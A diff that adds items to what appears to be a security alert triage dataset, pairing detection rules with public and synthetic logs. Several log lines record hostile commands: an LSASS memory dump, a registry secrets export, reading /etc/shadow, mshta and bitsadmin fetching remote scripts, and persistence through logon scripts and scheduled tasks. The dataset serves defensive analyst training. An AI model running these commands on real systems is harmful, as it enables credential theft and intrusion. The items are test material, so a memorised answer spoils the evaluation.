@@ -66,5 +66,635 @@
       "2026-11-06T19:42:30Z user=m.garcia result=success ip=198.51.100.77 country=NL device=unknown managed=false mfa=satisfied",
       "2026-11-06T19:44:02Z user=m.garcia action=read_mail ip=198.51.100.77 items=3"
     ]
+  },
+  {
+    "id": "A006",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario santos, rule 31122, recorded step: none",
+    "rule": "Web server 500 error code (Internal Error).",
+    "time": "2022-01-15T13:15:36Z",
+    "host": "cloud file server",
+    "context": "No other context was recorded.",
+    "logs": [
+      "cloud.dmz.smith.santos.com:443 172.21.129.224 - - [15/Jan/2022:13:15:36 +0000] \"GET /ocs/v2.php/apps/files_sharing/api/v1/shares?format=json&path=%2FDocuments%2FExample.odt&reshares=true HTTP/1.1\" 500 4234 \"-\" \"Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:86.0) Gecko/20100101 Firefox/86.0\""
+    ]
+  },
+  {
+    "id": "A007",
+    "source_type": "public, edited",
+    "source": "OTRF Security-Datasets, cmd_netsh_fw_mod_open_ports",
+    "rule": "Windows: firewall rule added",
+    "time": "2020-10-21T12:19:04Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-10-21T12:19:04Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\cmd.exe NewProcess=C:\\Windows\\System32\\netsh.exe CommandLine=netsh  advfirewall firewall add rule name=\"App Service\" action=allow dir=in protocol=TCP localport=450"
+    ]
+  },
+  {
+    "id": "A008",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario shaw, rule 31516, recorded step: wpscan",
+    "rule": "Suspicious URL access.",
+    "time": "2022-01-29T14:38:59Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "172.24.249.224 - - [29/Jan/2022:14:38:59 +0000] \"HEAD /wp-content/themes/wibar/ HTTP/1.1\" 404 146 \"https://intranet.thomasmurray.shaw.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:38:59 +0000] \"HEAD /wp-content/themes/wise/ HTTP/1.1\" 404 146 \"https://intranet.thomasmurray.shaw.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:38:59 +0000] \"HEAD /wp-content/themes/workscout/ HTTP/1.1\" 404 146 \"https://intranet.thomasmurray.shaw.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:38:59 +0000] \"HEAD /wp-content/themes/yaaburnee-themes/ HTTP/1.1\" 404 146 \"https://intranet.thomasmurray.shaw.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:38:59 +0000] \"HEAD /wp-content/themes/zoner/ HTTP/1.1\" 404 146 \"https://intranet.thomasmurray.shaw.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:38:59 +0000] \"HEAD /.wp-config.php.swp HTTP/1.1\" 404 146 \"https://intranet.thomasmurray.shaw.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\""
+    ]
+  },
+  {
+    "id": "A009",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario shaw, rule 31104, recorded step: dirb",
+    "rule": "Common web attack.",
+    "time": "2022-01-29T14:39:21Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "172.24.249.224 - - [29/Jan/2022:14:39:21 +0000] \"GET /moodle HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:39:21 +0000] \"GET /movies HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:39:21 +0000] \"GET /mp HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:39:21 +0000] \"GET /mp3 HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:39:21 +0000] \"GET /ms HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\"",
+      "172.24.249.224 - - [29/Jan/2022:14:39:21 +0000] \"GET /msadc HTTP/1.1\" 404 363 \"-\" \"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1)\""
+    ]
+  },
+  {
+    "id": "A010",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wardbeck, rule 5503, recorded step: none",
+    "rule": "PAM: User login failed.",
+    "time": "2022-01-19T08:05:58Z",
+    "host": "watkins-mail (mail server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 19 08:05:58 watkins-mail auth: pam_unix(dovecot:auth): authentication failure; logname= uid=0 euid=0 tty=dovecot ruser=emily.frost rhost=192.168.96.99  user=emily.frost",
+      "Jan 19 08:06:02 watkins-mail dovecot: imap-login: Disconnected (auth failed, 1 attempts in 4 secs): user=<emily.frost>, method=PLAIN, rip=192.168.96.99, lip=192.168.96.99, TLS, session=<W8sb2+rV8uTAqGBj>",
+      "Jan 19 08:06:02 watkins-mail HORDE: [horde] FAILED LOGIN for emily.frost to horde (192.168.98.47) [pid 31690 on line 198 of \"/usr/share/horde/login.php\"]",
+      "Jan 19 08:06:13 watkins-mail dovecot: imap-login: Login: user=<emily.frost>, method=PLAIN, rip=192.168.96.99, lip=192.168.96.99, mpid=4945, TLS, session=<DaH72+rV+OTAqGBj>",
+      "Jan 19 08:06:14 watkins-mail dovecot: imap-login: Login: user=<emily.frost>, method=PLAIN, rip=192.168.96.99, lip=192.168.96.99, mpid=4949, TLS, session=<VN8F3OrV/OTAqGBj>",
+      "Jan 19 08:06:51 watkins-mail dovecot: imap-login: Login: user=<emily.frost>, method=PLAIN, rip=192.168.96.99, lip=192.168.96.99, mpid=4955, TLS, session=<t5JJ3urVBOXAqGBj>"
+    ]
+  },
+  {
+    "id": "A011",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Windows: remote support tool started",
+    "time": "2026-11-20T15:14:29Z",
+    "host": "WS-066 (office workstation)",
+    "context": "The help desk uses a different remote support tool. Some outside software vendors use this one. No support ticket is open for WS-066.",
+    "logs": [
+      "2026-11-20T15:14:29Z WS-066 EventID=4688 User=m.rossi ParentProcess=C:\\Windows\\explorer.exe NewProcess=C:\\Users\\m.rossi\\Downloads\\remote-help.exe",
+      "2026-11-20T15:15:03Z WS-066 process=remote-help.exe dst=198.51.100.140 port=443 result=connected"
+    ]
+  },
+  {
+    "id": "A012",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wardbeck, rule 5402, recorded step: none",
+    "rule": "Successful sudo to ROOT executed.",
+    "time": "2022-01-21T10:24:25Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 21 10:24:25 intranet-server sudo:   hwhite : TTY=pts/0 ; PWD=/home/hwhite ; USER=root ; COMMAND=/usr/bin/tail /var/log/syslog"
+    ]
+  },
+  {
+    "id": "A013",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario shaw, rule 5402, recorded step: privilege_escalation",
+    "rule": "Successful sudo to ROOT executed.",
+    "time": "2022-01-29T15:21:04Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 29 15:20:51 intranet-server su[28625]: pam_unix(su:session): session opened for user gmarsh by (uid=33)",
+      "Jan 29 15:20:51 intranet-server systemd: pam_unix(systemd-user:session): session opened for user gmarsh by (uid=0)",
+      "Jan 29 15:21:02 intranet-server sudo:   gmarsh : TTY=pts/0 ; PWD=/var/www/intranet.thomasmurray.shaw.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=list",
+      "Jan 29 15:21:04 intranet-server sudo:   gmarsh : TTY=pts/0 ; PWD=/var/www/intranet.thomasmurray.shaw.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/ls -laR /root/",
+      "Jan 29 15:21:09 intranet-server sudo:   gmarsh : TTY=pts/0 ; PWD=/var/www/intranet.thomasmurray.shaw.info/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/cat /etc/shadow"
+    ]
+  },
+  {
+    "id": "A014",
+    "source_type": "public",
+    "source": "OTRF Security-Datasets, psh_lsass_memory_dump_comsvcs",
+    "rule": "Windows: memory dump of a process",
+    "time": "2020-10-18T07:50:05Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-10-18T07:50:05Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe NewProcess=C:\\Windows\\System32\\rundll32.exe CommandLine=\"C:\\Windows\\System32\\rundll32.exe\" C:\\windows\\System32\\comsvcs.dll MiniDump 756 C:\\Users\\wardog\\AppData\\Local\\Temp\\lsass-comsvcs.dmp full"
+    ]
+  },
+  {
+    "id": "A015",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "VPN: sign-in at an unusual hour",
+    "time": "2026-11-19T02:33:18Z",
+    "host": "VPN gateway",
+    "context": "s.ahmed normally works 09:00-18:00. A project deadline is due today, and some of the team are working late.",
+    "logs": [
+      "2026-11-19T02:33:18Z user=s.ahmed result=success ip=192.0.2.91 device=LAPTOP-SA managed=true mfa=satisfied",
+      "2026-11-19T02:36:40Z user=s.ahmed action=open_share path=\\\\files\\finance-archive"
+    ]
+  },
+  {
+    "id": "A016",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Windows: member added to Domain Admins group",
+    "time": "2026-11-14T17:52:10Z",
+    "host": "DC-01 (domain controller)",
+    "context": "adm-r.costa is a real administrator. No change ticket was found. The administrator has not replied yet.",
+    "logs": [
+      "2026-11-14T17:50:44Z DC-01 EventID=4624 LogonType=10 TargetUserName=adm-r.costa SourceIP=10.20.4.15",
+      "2026-11-14T17:52:10Z DC-01 EventID=4728 SubjectUserName=adm-r.costa Group=\"Domain Admins\" MemberAdded=svc-report"
+    ]
+  },
+  {
+    "id": "A017",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Linux: new scheduled task for root",
+    "time": "2026-11-16T04:18:07Z",
+    "host": "app-02 (internal application server)",
+    "context": "Two administrators share access to this server. Neither has confirmed the change yet.",
+    "logs": [
+      "Nov 16 04:17:51 app-02 sudo: opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/crontab -e",
+      "Nov 16 04:18:07 app-02 crontab[8812]: (root) REPLACE (root)",
+      "Nov 16 04:20:01 app-02 CRON[8840]: (root) CMD (/opt/scripts/sync.sh)"
+    ]
+  },
+  {
+    "id": "A018",
+    "source_type": "public",
+    "source": "OTRF Security-Datasets, cmd_psexec_lsa_secrets_dump",
+    "rule": "Windows: registry secrets exported",
+    "time": "2020-10-19T03:30:46Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-10-19T03:30:46Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\cmd.exe NewProcess=C:\\Users\\wardog\\Downloads\\PSTools\\PsExec.exe CommandLine=PsExec.exe  -accepteula -s reg save HKLM\\security\\policy\\secrets C:\\Users\\wardog\\AppData\\Local\\Temp\\secrets",
+      "2020-10-19T03:30:46Z WORKSTATION5 EventID=4688 User=WORKSTATION5$ ParentProcess=C:\\Windows\\System32\\services.exe NewProcess=C:\\Windows\\PSEXESVC.exe CommandLine=C:\\windows\\PSEXESVC.exe",
+      "2020-10-19T03:30:46Z WORKSTATION5 EventID=4688 User=WORKSTATION5$ ParentProcess=C:\\Windows\\PSEXESVC.exe NewProcess=C:\\Windows\\System32\\reg.exe CommandLine=\"reg\" save HKLM\\security\\policy\\secrets C:\\Users\\wardog\\AppData\\Local\\Temp\\secrets"
+    ]
+  },
+  {
+    "id": "A019",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wardbeck, rule 31510, recorded step: wpscan",
+    "rule": "CMS (WordPress or Joomla) brute force attempt.",
+    "time": "2022-01-23T12:11:41Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "10.132.56.81 - - [23/Jan/2022:12:11:40 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2678 \"https://intranet.hurstwong.wardbeck.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:41 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2645 \"https://intranet.hurstwong.wardbeck.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:41 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2680 \"https://intranet.hurstwong.wardbeck.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:41 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2682 \"https://intranet.hurstwong.wardbeck.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:41 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2681 \"https://intranet.hurstwong.wardbeck.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:41 +0000] \"POST /wp-login.php HTTP/1.1\" 200 2678 \"https://intranet.hurstwong.wardbeck.info\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\""
+    ]
+  },
+  {
+    "id": "A020",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario russellmitchell, rule 31151, recorded step: service_scans",
+    "rule": "Multiple web server 400 error codes from same source ip.",
+    "time": "2022-01-24T03:57:01Z",
+    "host": "172.19.130.68 (web gateway)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "192.168.230.122 - - [24/Jan/2022:03:57:01 +0000] \"GET / HTTP/1.0\" 403 3284 \"-\" \"-\"",
+      "192.168.230.122 - - [24/Jan/2022:03:57:01 +0000] \"GET /nmaplowercheck1642996621 HTTP/1.1\" 403 3284 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "192.168.230.122 - - [24/Jan/2022:03:57:01 +0000] \"POST /sdk HTTP/1.1\" 403 3284 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "192.168.230.122 - - [24/Jan/2022:03:57:01 +0000] \"GET / HTTP/1.1\" 403 344 \"-\" \"-\"",
+      "192.168.230.122 - - [24/Jan/2022:03:57:01 +0000] \"GET /HNAP1 HTTP/1.1\" 403 363 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "192.168.230.122 - - [24/Jan/2022:03:57:01 +0000] \"GET /HNAP1 HTTP/1.1\" 403 3284 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\""
+    ]
+  },
+  {
+    "id": "A021",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Antivirus: possible hacking tool found",
+    "time": "2026-11-21T09:26:47Z",
+    "host": "WS-190 (developer workstation)",
+    "context": "The detection is a low-confidence guess based on behaviour. The developer builds network testing tools as part of their job. The file has not been checked.",
+    "logs": [
+      "2026-11-21T09:26:47Z WS-190 detection=\"Heuristic.HackTool.Generic\" confidence=low file=C:\\dev\\build\\portcheck.exe action=quarantined user=t.berg"
+    ]
+  },
+  {
+    "id": "A022",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario santos, rule 5402, recorded step: privilege_escalation",
+    "rule": "Successful sudo to ROOT executed.",
+    "time": "2022-01-17T11:58:29Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 17 11:58:17 intranet-server su[20749]: pam_unix(su:session): session opened for user gmorgan by (uid=33)",
+      "Jan 17 11:58:17 intranet-server systemd: pam_unix(systemd-user:session): session opened for user gmorgan by (uid=0)",
+      "Jan 17 11:58:27 intranet-server sudo:  gmorgan : TTY=pts/1 ; PWD=/var/www/intranet.smith.santos.com/wp-content/uploads/2022/01 ; USER=root ; COMMAND=list",
+      "Jan 17 11:58:29 intranet-server sudo:  gmorgan : TTY=pts/1 ; PWD=/var/www/intranet.smith.santos.com/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/cat /etc/shadow",
+      "Jan 17 11:58:54 intranet-server sudo:  gmorgan : TTY=pts/1 ; PWD=/var/www/intranet.smith.santos.com/wp-content/uploads/2022/01 ; USER=root ; COMMAND=/bin/ls -laR /root/"
+    ]
+  },
+  {
+    "id": "A023",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wardbeck, rule 31101, recorded step: none",
+    "rule": "Web server 400 error code.",
+    "time": "2022-01-19T11:46:24Z",
+    "host": "cloud file server",
+    "context": "No other context was recorded.",
+    "logs": [
+      "cloud.dmz.hurstwong.wardbeck.info:443 10.132.57.136 - - [19/Jan/2022:11:46:24 +0000] \"GET /remote.php/dav/files/kdurham/Portugal.jpg?x=32&y=32&forceIcon=0&preview=1 HTTP/1.1\" 404 845 \"-\" \"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/97.0.4692.71 Safari/537.36\""
+    ]
+  },
+  {
+    "id": "A024",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Windows: security event log cleared",
+    "time": "2026-11-13T11:31:02Z",
+    "host": "LAB-VM3 (training lab machine)",
+    "context": "Lab machines are reset after every class. The reset script clears all logs. The class on LAB-VM3 ended at 11:30.",
+    "logs": [
+      "2026-11-13T11:31:00Z LAB-VM3 EventID=4688 User=lab-admin CommandLine=\"cmd.exe /c C:\\Lab\\reset.cmd\"",
+      "2026-11-13T11:31:02Z LAB-VM3 EventID=1102 SubjectUserName=lab-admin (audit log cleared)"
+    ]
+  },
+  {
+    "id": "A025",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario santos, rule 31509, recorded step: none",
+    "rule": "CMS (WordPress or Joomla) login attempt.",
+    "time": "2022-01-14T12:10:09Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "172.21.128.119 - - [14/Jan/2022:12:10:09 +0000] \"POST /wp-login.php HTTP/1.1\" 302 1173 \"https://intranet.smith.santos.com/wp-login.php?redirect_to=https%3A%2F%2Fintranet.smith.santos.com%2Fwp-admin%2F&reauth=1\" \"Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:86.0) Gecko/20100101 Firefox/86.0\""
+    ]
+  },
+  {
+    "id": "A026",
+    "source_type": "public, edited",
+    "source": "OTRF Security-Datasets, cmd_mshta_javascript_getobject_sct",
+    "rule": "Windows: mshta ran a remote script",
+    "time": "2020-10-22T02:21:37Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-10-22T02:21:37Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\cmd.exe NewProcess=C:\\Windows\\System32\\mshta.exe CommandLine=mshta.exe  javascript:a=(GetObject('script:https://files.example.net/mshta.sct')).Exec();close();",
+      "2020-10-22T02:21:38Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\mshta.exe NewProcess=C:\\Windows\\System32\\calc.exe CommandLine=\"C:\\Windows\\System32\\calc.exe\""
+    ]
+  },
+  {
+    "id": "A027",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Windows: new service installed",
+    "time": "2026-11-12T13:05:22Z",
+    "host": "WS-118 (office workstation)",
+    "context": "The company rolled out a printer driver update to all workstations between 13:00 and 14:00. The service name and signer match the rollout notice.",
+    "logs": [
+      "2026-11-12T13:05:22Z WS-118 EventID=7045 ServiceName=PrintDriverUpdate ImagePath=C:\\Program Files\\PrintVendor\\update.exe StartType=demand Account=LocalSystem",
+      "2026-11-12T13:05:23Z WS-118 file=C:\\Program Files\\PrintVendor\\update.exe signature=valid signer=\"Print Vendor Ltd\""
+    ]
+  },
+  {
+    "id": "A028",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario santos, rule 31151, recorded step: wpscan",
+    "rule": "Multiple web server 400 error codes from same source ip.",
+    "time": "2022-01-17T11:22:24Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "172.21.128.119 - - [17/Jan/2022:11:22:24 +0000] \"HEAD /fantastico_fileslist.txt HTTP/1.1\" 404 146 \"https://intranet.smith.santos.com\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.21.128.119 - - [17/Jan/2022:11:22:24 +0000] \"HEAD /searchreplacedb2.php HTTP/1.1\" 404 146 \"https://intranet.smith.santos.com\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.21.128.119 - - [17/Jan/2022:11:22:24 +0000] \"HEAD /wp-content/debug.log HTTP/1.1\" 404 146 \"https://intranet.smith.santos.com\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.21.128.119 - - [17/Jan/2022:11:22:24 +0000] \"HEAD /wp-content/backup-db/ HTTP/1.1\" 404 146 \"https://intranet.smith.santos.com\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.21.128.119 - - [17/Jan/2022:11:22:24 +0000] \"HEAD /installer-log.txt HTTP/1.1\" 404 146 \"https://intranet.smith.santos.com\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\"",
+      "172.21.128.119 - - [17/Jan/2022:11:22:24 +0000] \"GET /wp-content/mu-plugins/ HTTP/1.1\" 404 363 \"https://intranet.smith.santos.com\" \"WPScan v3.8.20 (https://wpscan.com/wordpress-security-scanner)\""
+    ]
+  },
+  {
+    "id": "A029",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario russellmitchell, rule 86601, recorded step: service_scans",
+    "rule": "ET SCAN Possible Nmap User-Agent Observed",
+    "time": "2022-01-24T03:57:01Z",
+    "host": "172.19.130.68 (web gateway)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2022-01-24T03:57:01.687867Z signature=\"ET SCAN Possible Nmap User-Agent Observed\" src=192.168.230.122:34642 dst=172.19.130.68:80 proto=TCP hostname=\"gateway.smith.russellmitchell.com\" http_method=\"POST\" url=\"/sdk\" http_user_agent=\"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\" status=\"403\""
+    ]
+  },
+  {
+    "id": "A030",
+    "source_type": "public",
+    "source": "OTRF Security-Datasets, cmd_userinitmprlogonscript_batch",
+    "rule": "Windows: logon script added in the registry",
+    "time": "2020-10-19T10:47:08Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-10-19T10:47:08Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\cmd.exe NewProcess=C:\\Windows\\System32\\reg.exe CommandLine=REG.exe  ADD HKCU\\Environment /v UserInitMprLogonScript /t REG_SZ /d C:\\Users\\wardog\\AppData\\Local\\Temp\\art.bat /f"
+    ]
+  },
+  {
+    "id": "A031",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario shaw, rule 9751, recorded step: none",
+    "rule": "Dovecot brute force attack (multiple auth failures).",
+    "time": "2022-01-27T15:29:54Z",
+    "host": "collinsbecker-mail (mail server)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "Jan 27 15:29:40 collinsbecker-mail auth: pam_unix(dovecot:auth): authentication failure; logname= uid=0 euid=0 tty=dovecot ruser=michael.sutton rhost=10.70.34.215  user=michael.sutton",
+      "Jan 27 15:29:47 collinsbecker-mail auth: pam_unix(dovecot:auth): authentication failure; logname= uid=0 euid=0 tty=dovecot ruser=michael.sutton rhost=10.70.34.215  user=michael.sutton",
+      "Jan 27 15:29:50 collinsbecker-mail auth: pam_unix(dovecot:auth): authentication failure; logname= uid=0 euid=0 tty=dovecot ruser=michael.sutton rhost=10.70.34.215  user=michael.sutton",
+      "Jan 27 15:29:54 collinsbecker-mail dovecot: imap-login: Disconnected (auth failed, 4 attempts in 22 secs): user=<michael.sutton>, method=PLAIN, rip=10.70.34.215, lip=10.70.34.215, TLS, session=<JFcl/JHW9oIKRiLX>",
+      "Jan 27 15:57:22 collinsbecker-mail auth: pam_unix(dovecot:auth): authentication failure; logname= uid=0 euid=0 tty=dovecot ruser=michael.sutton rhost=10.70.34.215  user=michael.sutton",
+      "Jan 27 15:57:38 collinsbecker-mail dovecot: imap-login: Login: user=<michael.sutton>, method=PLAIN, rip=10.70.34.215, lip=10.70.34.215, mpid=29428, TLS, session=<3uNkYJLWLIMKRiLX>"
+    ]
+  },
+  {
+    "id": "A032",
+    "source_type": "public, edited",
+    "source": "OTRF Security-Datasets, cmd_bitsadmin_download_psh_script",
+    "rule": "Windows: file download using bitsadmin",
+    "time": "2020-10-23T02:36:43Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-10-23T02:36:43Z WORKSTATION5 EventID=4688 User=wardog ParentProcess=C:\\Windows\\System32\\cmd.exe NewProcess=C:\\Windows\\System32\\bitsadmin.exe CommandLine=bitsadmin.exe  /transfer /Download /priority Foreground https://files.example.net/readme.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1"
+    ]
+  },
+  {
+    "id": "A033",
+    "source_type": "public",
+    "source": "AIT-ADS, scenario wardbeck, rule 31101, recorded step: service_scans",
+    "rule": "Web server 400 error code.",
+    "time": "2022-01-23T12:11:15Z",
+    "host": "intranet-server (internal website)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "10.132.56.81 - - [23/Jan/2022:12:11:15 +0000] \"GET /HNAP1 HTTP/1.1\" 404 3283 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:15 +0000] \"POST /sdk HTTP/1.1\" 404 3283 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:15 +0000] \"GET /nmaplowercheck1642939875 HTTP/1.1\" 404 3283 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:15 +0000] \"POST /sdk HTTP/1.1\" 404 360 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:15 +0000] \"GET /nmaplowercheck1642939875 HTTP/1.1\" 404 360 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\"",
+      "10.132.56.81 - - [23/Jan/2022:12:11:15 +0000] \"GET /HNAP1 HTTP/1.1\" 404 360 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)\""
+    ]
+  },
+  {
+    "id": "A034",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Data loss: large upload to cloud storage",
+    "time": "2026-11-15T18:20:33Z",
+    "host": "WS-142 (office workstation)",
+    "context": "The company allows this storage service. d.kim works in the video team, which often moves large files. The file contents are not recorded.",
+    "logs": [
+      "2026-11-15T18:04:10Z user=d.kim host=WS-142 dest=storage.example.com action=upload bytes=6100000000",
+      "2026-11-15T18:20:33Z user=d.kim host=WS-142 dest=storage.example.com action=upload bytes=7400000000"
+    ]
+  },
+  {
+    "id": "A035",
+    "source_type": "public",
+    "source": "OTRF Security-Datasets, schtask_create",
+    "rule": "Windows: scheduled task created on another computer",
+    "time": "2020-12-19T07:00:22Z",
+    "host": "WORKSTATION5 (Windows workstation)",
+    "context": "No other context was recorded.",
+    "logs": [
+      "2020-12-19T07:00:22Z WORKSTATION5 EventID=4688 User=pgustavo ParentProcess=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe NewProcess=C:\\Windows\\System32\\cmd.exe CommandLine=\"C:\\Windows\\system32\\cmd.exe\" /C schtasks /create /F /tn \\Microsoft\\Windows\\SoftwareProtectionPlatform\\EventCacheManager /tr \"C:\\Windows\\system32\\cmd.exe /C C:\\Windows\\System32\\notepad.exe\" /sc ONSTART /ru system /S WORKSTATION6",
+      "2020-12-19T07:00:22Z WORKSTATION5 EventID=4688 User=pgustavo ParentProcess=C:\\Windows\\System32\\cmd.exe NewProcess=C:\\Windows\\System32\\schtasks.exe CommandLine=schtasks  /create /F /tn \\Microsoft\\Windows\\SoftwareProtectionPlatform\\EventCacheManager /tr \"C:\\Windows\\system32\\cmd.exe /C C:\\Windows\\System32\\notepad.exe\" /sc ONSTART /ru system /S WORKSTATION6"
+    ]
+  },
+  {
+    "id": "A036",
+    "source_type": "synthetic",
+    "source": "written for this project",
+    "rule": "Windows: PowerShell started with an encoded command",
